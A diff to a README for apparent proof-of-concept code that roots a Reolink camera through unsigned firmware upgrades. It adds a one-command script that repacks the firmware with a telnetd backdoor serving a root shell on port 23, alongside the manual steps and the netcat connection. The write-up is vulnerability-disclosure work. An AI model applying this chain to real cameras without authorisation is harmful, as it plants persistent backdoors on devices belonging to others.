@@ -15,6 +15,18 @@ The `upgrade` binary validates a pak with: magic `0x32725913`, a board ID match,
 
 The `app` section is a UBI image holding a gzip squashfs. Only ~31 KB of headroom, so the backdoor is `ttd.c`: a 1,040-byte static ARM telnetd (`/mnt/app/ttd`, started from `vg_boot.sh`) that execs `/bin/sh` on port 23.
 
+One command does the whole chain — extract, inject, repack, upload:
+
+```bash
+uv run poc/1-unsigned-firmware/root.py <stock.pak> <camera-ip> <admin-password>
+sleep 60
+nc <camera-ip> 23   # uid=0(root)
+```
+
+Needs `mksquashfs`, `unsquashfs`, and `ubinize` (mtd-utils). `root.py` bumps the version to `4419_8888888888` and derives the upload filename from the stock pak name.
+
+The manual steps, if you want them:
+
 ```bash
 # extract the stock pak and app image
 uv run poc/1-unsigned-firmware/pak.py extract stock.pak out/
@@ -27,9 +39,6 @@ ubinize -o app-new.ubi -m 2048 -p 131072 app.ini
 uv run poc/1-unsigned-firmware/pak.py build stock.pak app-new.ubi pwn.pak
 uv run poc/1-unsigned-firmware/pwn_upload.py <camera-ip> <admin-password> pwn.pak \
   "IPC_NT1NA45MP.4419_8888888888.E1-Pro.5MP.WIFI18.PT.REOLINK.pak"
-
-sleep 60
-nc <camera-ip> 23   # uid=0(root)
 ```
 
 `pwn_upload.py` does `Login` -> `UpgradePrepare` -> chunked `Upgrade` (40960-byte chunks, multipart part `upgrade-package`, filename `<pakname>&<uuid>&<seq>&<total>`). The camera stays fully functional.
@@ -66,6 +75,7 @@ On the shared TLS key:
 
 ```
 poc/1-unsigned-firmware/
+  root.py        one command: extract, inject, repack, upload
   pak.py         pak list / extract / rebuild (swap app, fix CRC)
   pwn_upload.py  login + UpgradePrepare + chunked Upgrade
   ttd.c, ttd     1 KB static ARM telnetd
